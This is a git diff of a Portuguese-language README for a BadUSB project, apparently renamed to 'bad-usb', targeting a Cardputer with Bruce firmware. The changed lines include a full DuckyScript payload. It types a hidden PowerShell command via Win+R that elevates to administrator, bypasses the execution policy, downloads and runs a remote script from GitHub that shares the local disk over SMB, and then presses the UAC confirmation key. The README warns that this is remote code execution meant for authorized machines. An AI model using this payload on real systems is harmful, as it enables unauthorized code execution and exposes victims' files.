@@ -69,7 +69,7 @@ Os dois scripts PowerShell:
 ## Instalação rápida
 
 ```powershell
-git clone https://github.com/gui-bsx/ps1-scripts.git
+git clone https://github.com/gui-bsx/bad-usb.git
 ```
 
 Os scripts ficam dentro de `SMB/`, em subpastas separadas (`SMB/Documentos/` e `SMB/DiscoLocal/`). Copie os dois `.ps1` para uma pasta **sem espaços** e de caminho curto, por exemplo `C:\SMB` (é o caminho usado nos comandos do Win+R abaixo). Rode os comandos a partir da raiz do repositório clonado:
@@ -156,7 +156,7 @@ O teclado HID envia **posições de tecla**; o layout configurado no Bruce preci
 
 - Se o seu firmware Bruce só oferece **English** no Cardputer ADV, use o `duckyscript-launcher.txt` (ele digita apenas `smb-doc.cmd` ou `smb-disco.cmd`) **ou** adicione o layout English (US) no Windows e alterne com `Win+Space` antes de rodar o `duckyscript-remoto.txt`.
 - O **UAC** depende do idioma da interface do Windows: em pt-BR o botão é **Sim** (`ALT s`); em inglês é **Yes** (`ALT y`).
-- Os DuckyScripts remotos usam `-NoExit` e URLs curtas de `github.com/.../raw/main/...`; os comandos têm **251** e **232** caracteres (abaixo do limite de ~259 do Win+R).
+- Os DuckyScripts remotos usam `-NoExit` e URLs curtas de `github.com/.../raw/main/...`; os comandos têm **247** e **228** caracteres (abaixo do limite de ~259 do Win+R).
 
 ### Variante launcher (recomendada para Bruce em English + Windows pt-BR)
 
@@ -187,7 +187,7 @@ Use quando o layout do Bruce estiver alinhado ao Windows (por exemplo, `Portugue
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
 ENTER
 DELAY 2500
 ALT s
@@ -195,8 +195,8 @@ ALT s
 
 URLs usadas (redirecionam para o raw do branch `main`):
 
-- `https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1`
-- `https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1`
+- `https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1`
+- `https://github.com/gui-bsx/bad-usb/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1`
 
 > [!WARNING]
 > `irm ... | iex`/scriptblock executado como administrador é execução remota de código. Como o repositório é público, qualquer alteração futura em `main` será executada elevada em quem rodar o DuckyScript remoto. Use somente em máquinas suas/autorizadas; para fixar uma versão, troque `main` pelo hash do commit na URL.
@@ -367,7 +367,7 @@ Test-NetConnection IP-DO-PC -Port 445
 ## Estrutura do repositório
 
 ```text
-ps1-scripts/
+bad-usb/
 ├── README.md
 └── SMB/
     ├── DiscoLocal/
